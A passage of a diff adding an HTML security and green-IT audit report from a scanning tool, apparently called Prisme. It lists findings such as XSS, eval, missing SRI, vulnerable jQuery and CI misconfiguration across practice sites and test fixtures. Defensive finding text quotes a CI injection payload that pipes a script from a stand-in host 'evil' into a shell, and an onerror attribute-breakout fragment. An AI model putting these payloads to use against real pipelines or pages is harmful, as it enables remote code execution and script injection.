+<p><strong>Fix</strong>: Use textContent (or the framework&#x27;s escaping) instead of innerHTML / dangerouslySetInnerHTML / v-html; sanitise with DOMPurify if HTML is really needed.</p>
+<p class="muted">References: CWE-79, OWASP A05:2025 Injection</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/references.py#L116"><code>audit/references.py:116</code></a>: Raw HTML rendered by the framework. Check where the data comes from.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/rules/security.py#L51"><code>audit/rules/security.py:51</code></a>: Raw HTML rendered by the framework. Check where the data comes from.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/rules/security.py#L55"><code>audit/rules/security.py:55</code></a>: Template auto-escaping turned off. Check where the data comes from.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/reports/vitrine-v13/AUDIT.html#L237"><code>reports/vitrine-v13/AUDIT.html:237</code></a>: Raw HTML rendered by the framework. Check where the data comes from.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-00-echauffement/script.js#L13"><code>targets/audit-00-echauffement/script.js:13</code></a>: Unescaped HTML inserted into the DOM. User input reaches this call.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/js/main.js#L27"><code>targets/audit-01-vitrine/js/main.js:27</code></a>: Unescaped HTML inserted into the DOM. Check where the data comes from.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/tests/fixtures/site/js/app.js#L15"><code>tests/fixtures/site/js/app.js:15</code></a>: Test code (never deployed): severity lowered one level. Unescaped HTML inserted into the DOM. User input reaches this call.</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Dynamic code execution (eval / Function) <span class="muted">(3)</span></summary>
+<p><strong>Fix</strong>: Remove eval / new Function; parse data with JSON.parse or a lookup table.</p>
+<p class="muted">References: CWE-95, OWASP A05:2025 Injection</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/rules/security.py#L139"><code>audit/rules/security.py:139</code></a>: Code built at runtime is executed. Check where the data comes from.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/tests/fixtures/site/js/app.js#L14"><code>tests/fixtures/site/js/app.js:14</code></a>: Test code (never deployed): severity lowered one level. Code built at runtime is executed. User input reaches this call.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/tests/test_review.py#L25"><code>tests/test_review.py:25</code></a>: Test code (never deployed): severity lowered one level. Code built at runtime is executed. Check where the data comes from.</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> CDN file loaded without integrity check (SRI) <span class="muted">(10)</span></summary>
+<p><strong>Fix</strong>: Add integrity=&quot;sha384-...&quot; and crossorigin=&quot;anonymous&quot; (the CDN gives the hash), or host the file yourself.</p>
+<p class="muted">References: CWE-353, OWASP A08:2025 Software or Data Integrity Failures</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-00-echauffement/index.html#L9"><code>targets/audit-00-echauffement/index.html:9</code></a>: Script loaded from code.jquery.com without integrity: if the CDN or the file is compromised, the page runs whatever it serves.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L11"><code>targets/audit-01-vitrine/index.html:11</code></a>: Script loaded from cdnjs.cloudflare.com without integrity: if the CDN or the file is compromised, the page runs whatever it serves.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L12"><code>targets/audit-01-vitrine/index.html:12</code></a>: Script loaded from cdnjs.cloudflare.com without integrity: if the CDN or the file is compromised, the page runs whatever it serves.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L13"><code>targets/audit-01-vitrine/index.html:13</code></a>: Script loaded from cdnjs.cloudflare.com without integrity: if the CDN or the file is compromised, the page runs whatever it serves.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L14"><code>targets/audit-01-vitrine/index.html:14</code></a>: Script loaded from cdnjs.cloudflare.com without integrity: if the CDN or the file is compromised, the page runs whatever it serves.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/inscription.html#L10"><code>targets/audit-01-vitrine/inscription.html:10</code></a>: Script loaded from cdnjs.cloudflare.com without integrity: if the CDN or the file is compromised, the page runs whatever it serves.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/inscription.html#L11"><code>targets/audit-01-vitrine/inscription.html:11</code></a>: Script loaded from cdnjs.cloudflare.com without integrity: if the CDN or the file is compromised, the page runs whatever it serves.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L9"><code>targets/audit-01-vitrine/index.html:9</code></a>: Stylesheet loaded from cdnjs.cloudflare.com without integrity: if the CDN or the file is compromised, the page applies whatever it serves.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/inscription.html#L8"><code>targets/audit-01-vitrine/inscription.html:8</code></a>: Stylesheet loaded from cdnjs.cloudflare.com without integrity: if the CDN or the file is compromised, the page applies whatever it serves.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/tests/fixtures/site/index.html#L7"><code>tests/fixtures/site/index.html:7</code></a>: Test code (never deployed): severity lowered one level. Script loaded from cdnjs.cloudflare.com without integrity: if the CDN or the file is compromised, the page runs whatever it serves.</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Vulnerable dependency: jquery 3.4.1 <span class="muted">(11)</span></summary>
+<p><strong>Fix</strong>: Load jquery 3.5.0 or later (with its integrity hash), or install it with npm so that updates are tracked.</p>
+<p class="muted">References: OWASP A03:2025 Software Supply Chain Failures, CVE-2020-11022, CVE-2019-8331, CVE-2021-23337, CVE-2022-31129</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L11"><code>targets/audit-01-vitrine/index.html:11</code></a>: jquery 3.4.1 is below 3.5.0: CVE-2020-11022, XSS in the DOM manipulation methods (html(), append()). Loaded by this page. Source: Prisme&#x27;s offline table, not exhaustive.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L12"><code>targets/audit-01-vitrine/index.html:12</code></a>: bootstrap 3.3.7 is below 3.4.1: CVE-2019-8331, XSS in the tooltip and popover data-template, data-content and data-title options. Loaded by this page. Source: Prisme&#x27;s offline table, not exhaustive.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L13"><code>targets/audit-01-vitrine/index.html:13</code></a>: lodash 4.17.15 is below 4.17.21: CVE-2021-23337, command injection through template(). Loaded by this page. Source: Prisme&#x27;s offline table, not exhaustive.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L14"><code>targets/audit-01-vitrine/index.html:14</code></a>: moment 2.29.1 is below 2.29.4: CVE-2022-31129, denial of service (ReDoS) when parsing dates. Loaded by this page. Source: Prisme&#x27;s offline table, not exhaustive.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/inscription.html#L10"><code>targets/audit-01-vitrine/inscription.html:10</code></a>: jquery 3.4.1 is below 3.5.0: CVE-2020-11022, XSS in the DOM manipulation methods (html(), append()). Loaded by this page. Source: Prisme&#x27;s offline table, not exhaustive.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/inscription.html#L11"><code>targets/audit-01-vitrine/inscription.html:11</code></a>: moment 2.29.1 is below 2.29.4: CVE-2022-31129, denial of service (ReDoS) when parsing dates. Loaded by this page. Source: Prisme&#x27;s offline table, not exhaustive.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/package.json#L9"><code>targets/audit-01-vitrine/package.json:9</code></a>: bootstrap 3.3.7 is below 3.4.1: CVE-2019-8331, XSS in the tooltip and popover data-template, data-content and data-title options. The declared range excludes the fix. Source: Prisme&#x27;s offline table, not exhaustive.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/package.json#L10"><code>targets/audit-01-vitrine/package.json:10</code></a>: jquery 3.4.1 is below 3.5.0: CVE-2020-11022, XSS in the DOM manipulation methods (html(), append()). The declared range excludes the fix. Source: Prisme&#x27;s offline table, not exhaustive.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/package.json#L11"><code>targets/audit-01-vitrine/package.json:11</code></a>: lodash 4.17.15 is below 4.17.21: CVE-2021-23337, command injection through template(). The declared range excludes the fix. Source: Prisme&#x27;s offline table, not exhaustive.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/package.json#L12"><code>targets/audit-01-vitrine/package.json:12</code></a>: moment 2.29.1 is below 2.29.4: CVE-2022-31129, denial of service (ReDoS) when parsing dates. The declared range excludes the fix. Source: Prisme&#x27;s offline table, not exhaustive.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/tests/fixtures/site/index.html#L7"><code>tests/fixtures/site/index.html:7</code></a>: Test code (never deployed): severity lowered one level. jquery 3.4.1 is below 3.5.0: CVE-2020-11022, XSS in the DOM manipulation methods (html(), append()). Loaded by this page. Source: Prisme&#x27;s offline table, not exhaustive.</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Carousel builds HTML from unescaped API data <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Build the elements through the DOM API instead: create the img and set img.src = a.image, after checking that the URL scheme is http or https. Create the p and set p.textContent = a.titre + &#x27; — &#x27; + formaterDate(a.date). Then use .empty().append(...) instead of .html().</p>
+<p class="muted">References: CWE-79, OWASP A05:2025 Injection</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/js/main.js#L67"><code>targets/audit-01-vitrine/js/main.js:67</code></a>: The fields a.image and a.titre come from the /actualites API response. They are joined into an HTML string and passed to jQuery .html() without escaping. A news title containing markup, or an image value that breaks out of the src attribute (for example `&quot; onerror=&quot;...`), would run script </li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Directory listing enabled <span class="muted">(2)</span></summary>
+<p><strong>Fix</strong>: Turn directory listing off (autoindex off in nginx, Options -Indexes in Apache).</p>
+<p class="muted">References: CWE-548, OWASP A02:2025 Security Misconfiguration</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/nginx.conf#L9"><code>targets/audit-01-vitrine/nginx.conf:9</code></a>: autoindex on: anyone can list the files of the folder.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/tests/fixtures/site/nginx.conf#L5"><code>tests/fixtures/site/nginx.conf:5</code></a>: Test code (never deployed): severity lowered one level. autoindex on: anyone can list the files of the folder.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Unencrypted HTTP resource <span class="muted">(2)</span></summary>
+<p><strong>Fix</strong>: Use HTTPS for every external resource and API call.</p>
+<p class="muted">References: CWE-319, OWASP A04:2025 Cryptographic Failures</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/contact.html#L37"><code>targets/audit-01-vitrine/contact.html:37</code></a>: Resource or API loaded over plain HTTP. Check where the data comes from.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/js/config.js#L3"><code>targets/audit-01-vitrine/js/config.js:3</code></a>: Resource or API loaded over plain HTTP. Check where the data comes from.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Security headers missing <span class="muted">(2)</span></summary>
+<p><strong>Fix</strong>: Add Content-Security-Policy, X-Content-Type-Options: nosniff, Referrer-Policy and frame-ancestors (or X-Frame-Options), plus Strict-Transport-Security once HTTPS is on.</p>
+<p class="muted">References: CWE-693, OWASP A02:2025 Security Misconfiguration</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/nginx.conf#L1"><code>targets/audit-01-vitrine/nginx.conf:1</code></a>: Not set in this configuration: Content-Security-Policy, X-Content-Type-Options, Referrer-Policy, X-Frame-Options or frame-ancestors.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/tests/fixtures/site/nginx.conf#L1"><code>tests/fixtures/site/nginx.conf:1</code></a>: Test code (never deployed): severity lowered one level. Not set in this configuration: Content-Security-Policy, X-Content-Type-Options, Referrer-Policy, X-Frame-Options or frame-ancestors.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Server version disclosed <span class="muted">(2)</span></summary>
+<p><strong>Fix</strong>: Hide the version (server_tokens off in nginx, ServerTokens Prod in Apache).</p>
+<p class="muted">References: CWE-200, OWASP A02:2025 Security Misconfiguration</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/nginx.conf#L8"><code>targets/audit-01-vitrine/nginx.conf:8</code></a>: server_tokens on: the nginx version is sent in every response.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/tests/fixtures/site/nginx.conf#L6"><code>tests/fixtures/site/nginx.conf:6</code></a>: Test code (never deployed): severity lowered one level. server_tokens on: the nginx version is sent in every response.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> CORS open to every origin <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Restrict Access-Control-Allow-Origin to a list of known origins.</p>
+<p class="muted">References: CWE-942, OWASP A02:2025 Security Misconfiguration</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/nginx.conf#L12"><code>targets/audit-01-vitrine/nginx.conf:12</code></a>: Access-Control-Allow-Origin * on every response: any website can read what this server returns from a visitor&#x27;s browser.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> No dependency lock file <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Commit package-lock.json, poetry.lock or pinned requirements for reproducible builds.</p>
+<p class="muted">References: OWASP A03:2025 Software Supply Chain Failures</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/package.json#L1"><code>targets/audit-01-vitrine/package.json:1</code></a>: package.json without a lock file.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> CI token with broad permissions <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Add permissions: contents: read at the top of the workflow and widen per job only where needed.</p>
+<p class="muted">References: OWASP Top 10 CI/CD Security Risks: CICD-SEC-5 Insufficient PBAC, GitHub Actions security hardening</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/tests/fixtures/site/.github/workflows/greet.yml#L1"><code>tests/fixtures/site/.github/workflows/greet.yml:1</code></a>: Test code (never deployed): severity lowered one level. No top-level permissions: the job token gets the repository default, often read and write on everything.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Third-party GitHub Action not pinned to a commit <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Pin the action to a full commit SHA (uses: owner/action@&lt;40 hex&gt; # v1.2.3).</p>
+<p class="muted">References: OWASP Top 10 CI/CD Security Risks: CICD-SEC-3 Dependency Chain Abuse, GitHub Actions security hardening</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/tests/fixtures/site/.github/workflows/greet.yml#L10"><code>tests/fixtures/site/.github/workflows/greet.yml:10</code></a>: Test code (never deployed): severity lowered one level. some-org/comment-action@v2: a tag can be moved to other code by the action&#x27;s owner (or by whoever takes over the account).</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Untrusted text in a CI shell command <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Pass the value through an environment variable (env: TITLE: ${{ github.event.issue.title }}) and use &quot;$TITLE&quot;.</p>
+<p class="muted">References: OWASP Top 10 CI/CD Security Risks: CICD-SEC-4 Poisoned Pipeline Execution, CWE-78, GitHub Actions security hardening</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/tests/fixtures/site/.github/workflows/greet.yml#L12"><code>tests/fixtures/site/.github/workflows/greet.yml:12</code></a>: Test code (never deployed): severity lowered one level. Text controlled by whoever opens the issue or pull request is pasted into a shell command: a title such as `&quot;; curl evil | sh #` runs in the CI.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Base image not pinned <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Use a precise tag (node:22.11-alpine), or a digest (@sha256:...) for reproducible builds.</p>
+<p class="muted">References: OWASP A03:2025 Software Supply Chain Failures, Docker build best practices</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/tests/fixtures/site/Dockerfile#L1"><code>tests/fixtures/site/Dockerfile:1</code></a>: Test code (never deployed): severity lowered one level. node:latest: &quot;latest&quot; changes over time, so two builds of the same commit can differ.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Remote script piped to a shell during the build <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Download the file, check its checksum (sha256sum -c), then run it; or install from a package manager.</p>
+<p class="muted">References: CWE-494, OWASP A08:2025 Software or Data Integrity Failures</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/tests/fixtures/site/Dockerfile#L4"><code>tests/fixtures/site/Dockerfile:4</code></a>: Test code (never deployed): severity lowered one level. A script downloaded at build time is run without any check: whoever controls that URL controls the image.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Container runs as root <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Create a user and add USER &lt;name&gt; in the final stage.</p>
+<p class="muted">References: CWE-250, Docker build best practices</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/tests/fixtures/site/Dockerfile#L6"><code>tests/fixtures/site/Dockerfile:6</code></a>: Test code (never deployed): severity lowered one level. No USER instruction in the final stage: the container runs as root.</li>
+</ul></details>
+<h2 id="green">Green IT (52 findings)</h2>
+<details><summary><span class="sev major">major</span> Heavy image <span class="muted">(7)</span></summary>
+<p><strong>Fix</strong>: Compress the image and convert it to WebP/AVIF at the size it is actually displayed.</p>
+<p class="muted">References: RWEB 0049, RGESN 5.1, RGESN 5.2</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-00-echauffement/img/devanture.png"><code>targets/audit-00-echauffement/img/devanture.png</code></a>: 3920 KB (1600x1100 px). Measured: WebP at quality 80 weighs 594 KB, 85% less (3326 KB saved).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-00-echauffement/img/logo.png"><code>targets/audit-00-echauffement/img/logo.png</code></a>: 775 KB (600x600 px). Measured: WebP at quality 80 weighs 84 KB, 90% less (691 KB saved).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/img/galerie-1.png"><code>targets/audit-01-vitrine/img/galerie-1.png</code></a>: 2156 KB (1200x900 px). Measured: WebP at quality 80 weighs 305 KB, 86% less (1850 KB saved).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/img/galerie-2.png"><code>targets/audit-01-vitrine/img/galerie-2.png</code></a>: 2847 KB (1200x900 px). Measured: WebP at quality 80 weighs 370 KB, 87% less (2476 KB saved).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/img/galerie-3.png"><code>targets/audit-01-vitrine/img/galerie-3.png</code></a>: 2845 KB (1200x900 px). Measured: WebP at quality 80 weighs 388 KB, 87% less (2457 KB saved).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/img/galerie-4.png"><code>targets/audit-01-vitrine/img/galerie-4.png</code></a>: 2485 KB (1200x900 px). Measured: WebP at quality 80 weighs 362 KB, 86% less (2123 KB saved).</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/img/logo.png"><code>targets/audit-01-vitrine/img/logo.png</code></a>: 858 KB (800x800 px). Measured: WebP at quality 80 weighs 103 KB, 89% less (755 KB saved).</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Frequent polling <span class="muted">(2)</span></summary>
+<p><strong>Fix</strong>: Poll less often, cache, or switch to server push (SSE/WebSocket).</p>
+<p class="muted">References: RWEB 0021, RGESN 6.2</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-00-echauffement/script.js#L59"><code>targets/audit-00-echauffement/script.js:59</code></a>: Network request every 1000 ms.</li>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/js/main.js#L105"><code>targets/audit-01-vitrine/js/main.js:105</code></a>: Network request every 2000 ms (CONFIG.rafraichissementScores = 2000).</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Video or audio playing automatically <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Remove autoplay and add preload=&quot;none&quot;: playback should start on user action.</p>
+<p class="muted">References: RWEB 0106, RGESN 4.1</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/index.html#L31"><code>targets/audit-01-vitrine/index.html:31</code></a>: &lt;video src=&quot;https://media.club-tilleuls.example/video/presentation-saison-4k.mp4&quot; autoplay loop muted playsinline&gt;&lt;/video&gt;</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Full unminified Moment.js with all locales <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Drop Moment.js and use native Date/Intl.DateTimeFormat or an &lt;input type=&quot;date&quot;&gt; field. If a library is really needed, load a small one (day.js or date-fns with just the &#x27;fr&#x27; locale), minified and with defer.</p>
+<p class="muted">References: RWEB 0015, RGESN 6.5</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/inscription.html#L11"><code>targets/audit-01-vitrine/inscription.html:11</code></a>: The page loads the unminified moment-with-locales build. It bundles every locale and weighs several hundred KB, all to parse or format one birth date field. The script sits in &lt;head&gt; without defer, so it also blocks the first render.</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Network request inside a loop <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Batch the calls (bulk endpoint), cache them, or fetch the whole list in one request.</p>
+<p class="muted">References: RWEB 0021, RGESN 6.2, RGESN 7.1</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/js/main.js#L34"><code>targets/audit-01-vitrine/js/main.js:34</code></a>: Network call on every iteration of the loop at line 33.</li>
+</ul></details>
+<details><summary><span class="sev major">major</span> Scroll handler re-queries DOM on every event <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Use an IntersectionObserver registered once on the cards to toggle opacity, or at least cache the NodeList outside the handler and throttle with requestAnimationFrame.</p>
+<p class="muted">References: RWEB 0016, RGESN 6.2</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/targets/audit-01-vitrine/js/main.js#L97"><code>targets/audit-01-vitrine/js/main.js:97</code></a>: On every scroll event (dozens per second), the handler re-runs querySelectorAll and calls getBoundingClientRect for each card. This forces layout recalculation repeatedly and has no throttling, which wastes CPU and battery.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> File re-split into lines on every snippet <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Cache the split lines in FileInfo, for example in a _lines attribute filled on the first call, or keep a dict of path to lines in Index so each file is split only once.</p>
+<p class="muted">References: RWEB 0072, RGESN 6.2</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/context.py#L115"><code>audit/context.py:115</code></a>: FileInfo.lines() does text().split(&quot;\n&quot;) on every call and does not cache the result. snippet() is called for each definition it attaches, so a large file is split again each time it is used, even when the results are identical.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Rule title contains asterisks <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Replace asterisks with a clear description like &quot;Paste blocked in password field&quot;.</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/references.py#L95"><code>audit/references.py:95</code></a>: The rule title uses asterisks instead of a descriptive name, which is inconsistent with the codebase style.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Rule title contains asterisks <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Replace asterisks with a clear description like &quot;Sensitive file committed&quot;.</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/references.py#L106"><code>audit/references.py:106</code></a>: The rule title uses asterisks instead of a descriptive name.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Rule title contains asterisks <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Replace asterisks with a clear description like &quot;Server version disclosed&quot;.</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/references.py#L147"><code>audit/references.py:147</code></a>: The rule title uses asterisks instead of a descriptive name.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Rule title contains asterisks <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Replace asterisks with a clear description like &quot;Site served over plain HTTP&quot;.</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/references.py#L148"><code>audit/references.py:148</code></a>: The rule title uses asterisks instead of a descriptive name.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> SARIF generation loads all findings <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Optimize the sarif generation by pre-computing invariant data (like rule definitions) outside the loop.</p>
+<ul>
+<li><a href="https://github.com/guillsh/prisme-audit/blob/3d3f46f28a7ddf57706446ae415abf5994fcd859/audit/report.py#L100"><code>audit/report.py:100</code></a>: The sarif function iterates over the entire kept list to build rules and results, potentially repeating expensive operations like regex lookups or string formatting for every finding.</li>
+</ul></details>
+<details><summary><span class="sev minor">minor</span> Counter used in loop for grouping <span class="muted">(1)</span></summary>
+<p><strong>Fix</strong>: Replace the loop with `Counter(f.kind for f in kept)` before processing.</p>
+<p class="muted">References: RWEB 0016, RGESN 6.2</p>
+<ul>
